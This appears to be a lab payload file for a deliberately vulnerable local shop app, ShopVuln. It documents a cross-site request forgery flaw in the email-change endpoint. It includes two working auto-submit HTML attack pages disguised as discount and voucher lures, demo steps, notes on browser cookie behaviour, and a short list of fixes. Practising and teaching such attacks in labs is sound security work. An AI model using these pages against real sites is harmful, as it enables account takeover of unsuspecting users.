@@ -1,0 +1,80 @@
+==============================================================
+              CSRF - EMAIL CHANGE PAYLOADS
+==============================================================
+Target      : ShopVuln (local lab) - http://127.0.0.1:8787/?page=email
+Vulnerable  : includes/customer.php (email case) + public/index.php (token never verified)
+Weaknesses  : no CSRF token, no current password, no verification code
+Request     : POST /?page=email   body: email=<new address>
+Cookie      : no SameSite attribute (see section 3 for browser behaviour)
+Listener    : python3 -m http.server 9000 --bind 127.0.0.1
+
+
+--------------------------------------------------------------
+0. Legit request (captured in Burp)
+--------------------------------------------------------------
+POST /?page=email HTTP/1.1
+Host: 127.0.0.1:8787
+Content-Type: application/x-www-form-urlencoded
+Cookie: shopvuln_session=<victim-session>
+
+email=new%40shopvuln.test
+
+Note: no csrf, no password, no code -> nothing the attacker can't guess.
+
+
+--------------------------------------------------------------
+1. Auto-submit attack page   (save as csrf.html)
+--------------------------------------------------------------
+<html>
+  <body>
+    <h3>Loading your discount...</h3>
+    <form id="x" action="http://127.0.0.1:8787/?page=email" method="POST">
+      <input type="hidden" name="email" value="attacker@shopvuln.test">
+    </form>
+    <script>document.getElementById('x').submit();</script>
+  </body>
+</html>
+
+
+--------------------------------------------------------------
+2. Hidden version (victim stays on attacker page)
+--------------------------------------------------------------
+<html>
+  <body>
+    <h3>Congratulations! You won a $50 voucher.</h3>
+    <iframe name="hide" style="display:none"></iframe>
+    <form id="x" target="hide" action="http://127.0.0.1:8787/?page=email" method="POST">
+      <input type="hidden" name="email" value="attacker@shopvuln.test">
+    </form>
+    <script>document.getElementById('x').submit();</script>
+  </body>
+</html>
+
+
+--------------------------------------------------------------
+3. Demo steps
+--------------------------------------------------------------
+1. mkdir /tmp/csrf && cd /tmp/csrf   (save csrf.html here)
+2. python3 -m http.server 9000 --bind 127.0.0.1
+3. Victim signs in at http://127.0.0.1:8787/ (e.g. alex)
+4. Victim opens   http://127.0.0.1:9000/csrf.html  (same browser)
+5. Open Account -> Profile : email is now attacker@shopvuln.test
+
+Cookie has no SameSite attribute. What each browser does:
+  Firefox          -> treats it as None -> works from any site
+  Chrome / Edge    -> treats it as Lax by default, BUT allows cross-site
+                      POST for 2 minutes after the cookie is set
+  Always works     -> attack page on 127.0.0.1:<other port> (same site,
+                      port is ignored), in every browser
+
+Each email must be unique: use a new address per victim/run
+(e.g. attacker1@shopvuln.test, attacker2@shopvuln.test).
+
+
+--------------------------------------------------------------
+4. Fix (for discussion)
+--------------------------------------------------------------
+- Verify the session-bound CSRF token on every POST (hash_equals)
+- Ask for the current password before changing the email
+- Send a confirmation code to the NEW address before applying it
+- Keep SameSite=Lax/Strict on the session cookie
